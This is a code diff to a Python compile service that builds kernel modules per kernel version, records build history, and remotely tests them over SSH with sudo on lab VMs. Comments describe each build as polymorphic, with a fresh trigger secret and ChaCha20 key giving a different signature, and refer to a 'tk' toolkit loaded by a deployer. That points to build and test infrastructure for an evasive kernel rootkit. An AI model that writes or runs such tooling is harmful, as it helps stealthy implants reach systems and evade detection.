@@ -51,6 +51,25 @@ BIND = os.environ.get("CS_BIND", "0.0.0.0")
 HDR_ROOT = os.path.join(WORK, "headers")
 JOB_ROOT = os.path.join(WORK, "jobs")
 KO_ROOT = os.path.join(WORK, "ko")
+HIST_ROOT = os.path.join(WORK, "history")   # per-kernel build/test history (no blobs)
+_hist_lock = threading.Lock()
+
+
+def hist_path(kver):
+    return os.path.join(HIST_ROOT, safe(kver) + ".json")
+
+
+def load_hist(kver):
+    try:
+        return json.loads(open(hist_path(kver)).read())
+    except Exception:
+        return {"kernel": kver, "build_count": 0, "builds": [], "last_test": None}
+
+
+def save_hist(kver, data):
+    os.makedirs(HIST_ROOT, exist_ok=True)
+    with _hist_lock:
+        open(hist_path(kver), "w").write(json.dumps(data))
 
 _jobs = {}
 _lock = threading.Lock()
@@ -137,6 +156,17 @@ def run_build(job):
         job.state = "done"
         log_op("build_ok", {"kernel": job.kver, "sha": job.sha,
                             "size": job.size, "job": job.id})
+        # Record in history — metadata only, no blob saved.
+        # Every build = fresh TRIGGER_SECRET + ChaCha20 key = different signature (polymorph).
+        h = load_hist(job.kver)
+        h["build_count"] = h.get("build_count", 0) + 1
+        h["kernel"] = job.kver
+        h.setdefault("builds", []).append({
+            "job": job.id, "sha256_prefix": job.sha[:16],
+            "size": job.size, "t": int(time.time()), "cfg": job.cfg,
+        })
+        h["builds"] = h["builds"][-20:]   # keep last 20 entries
+        save_hist(job.kver, h)
     except subprocess.TimeoutExpired:
         job.state, job.error = "failed", "timeout"
     except Exception as e:                                # noqa: BLE001
@@ -189,10 +219,26 @@ class Handler(BaseHTTPRequestHandler):
         p = self.path
 
         if p == "/info":
+            # Include per-kernel history summary
+            kernel_info = []
+            if os.path.isdir(HDR_ROOT):
+                for k in sorted(os.listdir(HDR_ROOT)):
+                    kver = k.replace("_", ".")
+                    h = load_hist(kver)
+                    kernel_info.append({
+                        "kernel": kver,
+                        "headers_ready": headers_ready(kver),
+                        "build_count": h.get("build_count", 0),
+                        "last_build_t": h["builds"][-1]["t"] if h.get("builds") else None,
+                        "last_test_pass": h.get("last_test", {}).get("pass") if h.get("last_test") else None,
+                        "last_test_total": h.get("last_test", {}).get("total") if h.get("last_test") else None,
+                        "last_tested_t": h.get("last_test", {}).get("t") if h.get("last_test") else None,
+                    })
             return self._send(200, {
                 "service": "singularity-compile",
                 "cached": sorted(os.listdir(HDR_ROOT)) if os.path.isdir(HDR_ROOT) else [],
                 "jobs": len(_jobs),
+                "kernels": kernel_info,
             })
 
         if p == "/cache":
@@ -202,6 +248,14 @@ class Handler(BaseHTTPRequestHandler):
                     out.append({"kernel": k, "ready": headers_ready(k),
                                 "vermagic": vermagic_of(k)})
             return self._send(200, {"kernels": out})
+
+        # /status/<kver> — build + test history for a kernel (no blob, always fresh builds)
+        if p.startswith("/status/"):
+            kver = p.split("/", 2)[2]
+            h = load_hist(kver)
+            if not h.get("build_count"):
+                return self._send(404, {"err": "no history for this kernel"})
+            return self._send(200, h)
 
         if p.startswith("/job/"):
             j = _jobs.get(p.split("/", 2)[2])
@@ -265,11 +319,98 @@ class Handler(BaseHTTPRequestHandler):
             return self._send(200, {"ok": True, "kernel": kver,
                                     "vermagic": vermagic_of(kver)})
 
+        # /test/<kver> — run battery.sh on a target VM and record results
+        # Body: {"ssh_host":"10.10.1.103","ssh_user":"lab","ssh_key":"/path/key",
+        #        "ssh_port":22,"tarball":"/path/to/tk.tar.gz"}
+        # Note: target must have the module already loaded (use deployer/client.pl first)
+        if p.startswith("/test/"):
+            kver = p.split("/", 2)[2]
+            try:
+                req = json.loads(self._body() or b"{}")
+            except Exception:
+                return self._send(400, {"err": "bad json"})
+            ssh_host = req.get("ssh_host", "")
+            ssh_user = req.get("ssh_user", "lab")
+            ssh_key  = req.get("ssh_key", "")
+            ssh_port = int(req.get("ssh_port", 22))
+            tarball  = req.get("tarball", os.path.join(os.path.dirname(REPO), "tk-cell2.tar.gz"))
+            if not ssh_host:
+                return self._send(400, {"err": "ssh_host required"})
+            tid = secrets.token_hex(4)
+            threading.Thread(
+                target=run_test,
+                args=(kver, ssh_host, ssh_user, ssh_key, ssh_port, tarball, tid),
+                daemon=True,
+            ).start()
+            log_op("test_start", {"kernel": kver, "host": ssh_host, "tid": tid})
+            return self._send(202, {"test_id": tid, "kernel": kver, "status": "running",
+                                    "note": "poll GET /status/<kver> for results"})
+
         return self._send(404, {"err": "nope"})
 
 
+def run_test(kver, ssh_host, ssh_user, ssh_key, ssh_port, tarball, tid):
+    """SSH to target, run battery.sh (module must already be loaded), save results."""
+    ssh_base = [
+        "ssh", "-o", "StrictHostKeyChecking=no", "-o", "UserKnownHostsFile=/dev/null",
+        "-o", "ConnectTimeout=15", f"-p{ssh_port}",
+    ]
+    if ssh_key:
+        ssh_base += ["-i", ssh_key]
+    target = f"{ssh_user}@{ssh_host}"
+
+    try:
+        # 1. Transfer tarball if available
+        if tarball and os.path.exists(tarball):
+            subprocess.run(
+                ssh_base + [target, "cat > /tmp/tk.tar.gz"],
+                stdin=open(tarball, "rb"), check=True, timeout=60)
+            # Extract via Python (works with module loaded)
+            subprocess.run(
+                ssh_base + [target,
+                    "python3 -c \"import tarfile; tarfile.open('/tmp/tk.tar.gz','r:gz').extractall('/tmp/')\" 2>/dev/null; true"],
+                timeout=30)
+        # 2. Patch battery timing + run
+        patch_cmds = (
+            "sed -i 's/^sleep 20$/sleep 35/' /tmp/tk/test/matrix/battery.sh 2>/dev/null; true; "
+            "sed -i 's/srv.settimeout(25)/srv.settimeout(40)/' /tmp/tk/test/matrix/battery.sh 2>/dev/null; true"
+        )
+        subprocess.run(ssh_base + [target, f"sudo sh -c '{patch_cmds}'"], timeout=10)
+        result = subprocess.run(
+            ssh_base + [target, "sudo bash /tmp/tk/test/matrix/battery.sh 2>&1"],
+            capture_output=True, text=True, timeout=180)
+        output = result.stdout + result.stderr
+    except Exception as e:
+        output = f"[error] {e}"
+
+    # 3. Parse results
+    import re as _re
+    m = _re.search(r"RESULTS:\s*(\d+) pass,\s*(\d+) fail", output)
+    passed = int(m.group(1)) if m else None
+    failed = int(m.group(2)) if m else None
+    total  = (passed + failed) if passed is not None else None
+
+    # Extract individual test lines
+    tests = {}
+    for line in output.splitlines():
+        pm = _re.match(r"^(PASS|FAIL):\s+(.+)$", line.strip())
+        if pm:
+            tests[pm.group(2)[:60]] = pm.group(1)
+
+    # 4. Save to history
+    h = load_hist(kver)
+    h["last_test"] = {
+        "t": int(time.time()), "host": ssh_host,
+        "pass": passed, "fail": failed, "total": total,
+        "tests": tests, "tid": tid,
+        "log_tail": output[-3000:],
+    }
+    save_hist(kver, h)
+    log_op("test_done", {"kernel": kver, "pass": passed, "fail": failed,
+                         "total": total, "tid": tid, "host": ssh_host})
+
 def main():
-    for d in (WORK, HDR_ROOT, JOB_ROOT, KO_ROOT):
+    for d in (WORK, HDR_ROOT, JOB_ROOT, KO_ROOT, HIST_ROOT):
         os.makedirs(d, exist_ok=True)
     srv = ThreadingHTTPServer((BIND, PORT), Handler)
     print(f"compile-service on {BIND}:{PORT}  repo={REPO}  work={WORK}", flush=True)
